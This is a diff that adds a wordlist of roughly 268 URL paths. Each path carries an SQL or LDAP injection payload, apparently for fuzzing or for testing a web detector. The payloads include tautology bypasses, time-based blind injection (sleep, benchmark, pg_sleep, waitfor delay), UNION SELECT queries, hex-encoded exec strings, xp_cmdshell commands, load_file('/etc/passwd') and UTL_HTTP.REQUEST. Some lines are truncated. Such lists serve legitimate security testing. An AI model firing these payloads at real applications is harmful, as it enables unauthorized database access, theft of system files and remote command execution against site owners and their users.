@@ -1,0 +1,268 @@
+/admin?id=)%20or%20('x'='x
+/product?id=%20or%201=1
+/admin?id=; execute immediate 'sel' || 'ect us' || 'er'
+/login?user=benchmark(10000000,MD5(1))#
+/search?q=update
+/product?id=";waitfor delay '0:0:__TIME__'--
+/product?id=1) or pg_sleep(__TIME__)--
+/api/data?query=||(elt(-3+5,bin(15),ord(10),hex(char(45))))
+/api/data?query="hi"") or (""a""=""a"
+/api/data?query=delete
+/api/data?query=like
+/admin?id=" or sleep(__TIME__)#
+/api/data?query=pg_sleep(__TIME__)--
+/api/data?query=*(|(objectclass=*))
+/product?id=declare @q nvarchar (200) 0x730065006c00650063 ...
+/admin?id=or 0=0 #
+/search?q=insert
+/search?q=1) or sleep(__TIME__)#
+/login?user=) or ('a'='a
+/login?user=; exec xp_regread
+/admin?id=*|
+/admin?id=@var select @var as var into temp end --
+/api/data?query=1)) or benchmark(10000000,MD5(1))#
+/api/data?query=asc
+/login?user=(||6)
+/api/data?query="a"" or 3=3--"
+/admin?id=" or benchmark(10000000,MD5(1))#
+/api/data?query=# from wapiti
+/admin?id=or 0=0 --
+/login?user=1 waitfor delay '0:0:10'--
+/admin?id=or 'a'='a
+/api/data?query=hi or 1=1 --"
+/login?user=or a = a
+/search?q=UNION ALL SELECT
+/search?q=) or sleep(__TIME__)='
+/login?user=)) or benchmark(10000000,MD5(1))#
+/login?user=hi' or 'a'='a
+/search?q=0
+/login?user=21 %
+/api/data?query=limit
+/api/data?query=or 1=1
+/product?id=or 2 > 1
+/api/data?query=")) or benchmark(10000000,MD5(1))#
+/login?user=PRINT
+/login?user=hi') or ('a'='a
+/api/data?query=or 3=3
+/api/data?query=));waitfor delay '0:0:__TIME__'--
+/product?id=a' waitfor delay '0:0:10'--
+/product?id=1;(load_file(char(47,101,116,99,47,112,97,115, ...
+/product?id=or%201=1
+/product?id=1 or sleep(__TIME__)#
+/product?id=or 1=1
+/product?id=and 1 in (select var from temp)--
+/search?q=or '7659'='7659
+/login?user=or 'text' = n'text'
+/product?id=--
+/api/data?query=or 1=1 or ''='
+/search?q=declare @s varchar (200) select @s = 0x73656c6 ...
+/login?user=exec xp
+/product?id=; exec master..xp_cmdshell 'ping 172.10.1.255'--
+/api/data?query=3.10E+17
+/search?q=" or pg_sleep(__TIME__)--
+/search?q=x' AND email IS NULL; --
+/admin?id=&
+/login?user=admin' or '
+/api/data?query=or 'unusual' = 'unusual'
+/admin?id=//
+/product?id=truncate
+/admin?id=1) or benchmark(10000000,MD5(1))#
+/login?user=\x27UNION SELECT
+/login?user=declare @s varchar(200) select @s = 0x77616974 ...
+/api/data?query=tz_offset
+/product?id=sqlvuln
+/search?q="));waitfor delay '0:0:__TIME__'--
+/product?id=||6
+/search?q=or%201=1 --
+/search?q=%2A%28%7C%28objectclass%3D%2A%29%29
+/login?user=or a=a
+/search?q=) union select * from information_schema.tables;
+/api/data?query=PRINT @@variable
+/product?id=or isNULL(1/0) /*
+/search?q=26 %
+/product?id=" or "a"="a
+/admin?id=(sqlvuln)
+/admin?id=x' AND members.email IS NULL; --
+/search?q=or 1=1--
+/api/data?query=and 1=( if((load_file(char(110,46,101,120,11 ...
+/admin?id=0x770061006900740066006F0072002000640065006C00 ...
+/api/data?query=%20'sleep%2050'
+/search?q=as
+/admin?id=1)) or pg_sleep(__TIME__)--
+/product?id=/**/or/**/1/**/=/**/1
+/api/data?query=union all select @@version--
+/product?id=,@variable
+/search?q=(sqlattempt2)
+/product?id=or (EXISTS)
+/admin?id=t'exec master..xp_cmdshell 'nslookup www.googl ...
+/api/data?query=%20$(sleep%2050)
+/api/data?query=1 or benchmark(10000000,MD5(1))#
+/login?user=%20or%20''='
+/login?user=||UTL_HTTP.REQUEST
+/api/data?query=or pg_sleep(__TIME__)--
+/admin?id=hi' or 'x'='x';
+/product?id=") or sleep(__TIME__)="
+/product?id=or 'whatever' in ('whatever')
+/admin?id=; begin declare @var varchar(8000) set @var=' ...
+/login?user=union select 1,load_file('/etc/passwd'),1,1,1;
+/login?user=0x77616974666F722064656C61792027303A303A313027 ...
+/login?user=exec(@s)
+/admin?id=) or pg_sleep(__TIME__)--
+/login?user=union select
+/api/data?query=or sleep(__TIME__)#
+/admin?id=select * from information_schema.tables--
+/login?user=a' or 1=1--
+/api/data?query=a' or 'a' = 'a
+/api/data?query=declare @s varchar(22) select @s =
+/admin?id=or 2 between 1 and 3
+/login?user=or a=a--
+/product?id=or '1'='1
+/api/data?query=|
+/product?id=or sleep(__TIME__)='
+/login?user=or 1 --'
+/product?id=or 0=0 #"
+/search?q=having
+/api/data?query=a'
+/api/data?query=" or isNULL(1/0) /*
+/api/data?query=declare @s varchar (8000) select @s = 0x73656c ...
+/search?q=â or 1=1 --
+/admin?id=char%4039%41%2b%40SELECT
+/api/data?query=order by
+/api/data?query=bfilename
+/search?q=having 1=1--
+/product?id=) or benchmark(10000000,MD5(1))#
+/admin?id=or username like char(37);
+/api/data?query=;waitfor delay '0:0:__TIME__'--
+/login?user=" or 1=1--
+/admin?id=x' AND userid IS NULL; --
+/product?id=*/*
+/login?user=or 'text' > 't'
+/login?user=(select top 1
+/admin?id=or benchmark(10000000,MD5(1))#
+/admin?id=");waitfor delay '0:0:__TIME__'--
+/admin?id=a' or 3=3--
+/search?q=-- &password=
+/search?q=group by userid having 1=1--
+/api/data?query=or ''='
+/api/data?query=; exec master..xp_cmdshell
+/admin?id=%20or%20x=x
+/login?user=select
+/login?user=")) or sleep(__TIME__)="
+/product?id=0x730065006c0065006300740020004000400076006500 ...
+/admin?id=hi' or 1=1 --
+/product?id=") or pg_sleep(__TIME__)--
+/login?user=%20or%20'x'='x
+/search?q=or 'something' = 'some'+'thing'
+/search?q=exec sp
+/product?id=29 %
+/api/data?query=(
+/search?q=Ã½ or 1=1 --
+/api/data?query=1 or pg_sleep(__TIME__)--
+/search?q=0 or 1=1
+/login?user=) or (a=a
+/product?id=uni/**/on sel/**/ect
+/login?user=replace
+/search?q=%27%20or%201=1
+/api/data?query=)) or pg_sleep(__TIME__)--
+/api/data?query=%7C
+/product?id=x' AND 1=(SELECT COUNT(*) FROM tabname); --
+/login?user=&apos;%20OR
+/search?q=; or '1'='1'
+/admin?id=declare @q nvarchar (200) select @q = 0x770061 ...
+/product?id=1 or 1=1
+/search?q=; exec ('sel' + 'ect us' + 'er')
+/api/data?query=23 OR 1=1
+/search?q=/
+/search?q=anything' OR 'x'='x
+/login?user=declare @q nvarchar (4000) select @q =
+/api/data?query=or 0=0 --
+/api/data?query=desc
+/admin?id=||'6
+/admin?id=)
+/product?id=1)) or sleep(__TIME__)#
+/product?id=or 0=0 #
+/login?user=select name from syscolumns where id = (sele ...
+/admin?id=hi or a=a
+/admin?id=*(|(mail=*))
+/product?id=password:*/=1--
+/admin?id=distinct
+/search?q=);waitfor delay '0:0:__TIME__'--
+/search?q=to_timestamp_tz
+/login?user=") or benchmark(10000000,MD5(1))#
+/login?user=UNION SELECT
+/api/data?query=%2A%28%7C%28mail%3D%2A%29%29
+/admin?id=+sqlvuln
+/search?q=or 1=1 /*
+/search?q=)) or sleep(__TIME__)='
+/api/data?query=or 1=1 or ""=
+/admin?id=or 1 in (select @@version)--
+/product?id=sqlvuln;
+/api/data?query=union select * from users where login = char ...
+/admin?id=x' or 1=1 or 'x'='y
+/admin?id=28 %
+/api/data?query=â or 3=3 --
+/search?q=@variable
+/login?user=or '1'='1'--
+/api/data?query="a"" or 1=1--"
+/api/data?query=//*
+/product?id=%2A%7C
+/product?id=" or 0=0 --
+/login?user=")) or pg_sleep(__TIME__)--
+/api/data?query=?
+/product?id=or 1/*
+/api/data?query=!
+/admin?id='
+/login?user=or a = a
+/product?id=declare @q nvarchar (200) select @q = 0x770061006900740066006F0072002000640065006C00610079002000270030003A0030003A0031003000270000 exec(@q)
+/search?q=declare @s varchar(200) select @s = 0x77616974666F722064656C61792027303A303A31302700 exec(@s)
+/admin?id=declare @q nvarchar (200) 0x730065006c00650063007400200040004000760065007200730069006f006e00 exec(@q)
+/product?id=declare @s varchar (200) select @s = 0x73656c65637420404076657273696f6e exec(@s)
+/login?user=' or 1=1
+/login?user= or 1=1 --
+/api/data?query=x' OR full_name LIKE '%Bob%
+/product?id='; exec master..xp_cmdshell 'ping 172.10.1.255'--
+/api/data?query='%20or%20''='
+/admin?id='%20or%20'x'='x
+/search?q=')%20or%20('x'='x
+/search?q=' or 0=0 --
+/login?user=' or 0=0 #
+/login?user=or 0=0 #"
+/search?q=' or 1=1--
+/login?user=' or '1'='1'--
+/admin?id=' or 1 --'
+/product?id=or 1=1--
+/product?id=' or 1=1 or ''='
+/api/data?query=or 1=1 or ""=
+/login?user=' or a=a--
+/admin?id=or a=a
+/admin?id=') or ('a'='a
+/product?id='hi' or 'x'='x';
+/login?user=or
+/product?id=procedure
+/login?user=handler
+/login?user=' or username like '%
+/login?user=' or uname like '%
+/login?user=' or userid like '%
+/api/data?query=' or uid like '%
+/admin?id=' or user like '%
+/api/data?query='; exec master..xp_cmdshell
+/search?q='; exec xp_regread
+/product?id=t'exec master..xp_cmdshell 'nslookup www.google.com'--
+/admin?id=--sp_password
+/search?q=' UNION SELECT
+/login?user=' UNION ALL SELECT
+/admin?id=' or (EXISTS)
+/login?user=' (select top 1
+/search?q='||UTL_HTTP.REQUEST
+/login?user=1;SELECT%20*
+/product?id=<>"'%;)(&+
+/admin?id='%20or%201=1
+/api/data?query='sqlattempt1
+/admin?id=%28
+/admin?id=%29
+/search?q=%26
+/login?user=%21
+/product?id=' or ''='
+/search?q=' or 3=3
+/login?user= or 3=3 --
+/api/data?query=%C0%80%27%C0%80%C0%80%C0%80O%C0%82R%C0%80%C0%801%C0%80%C0%A11
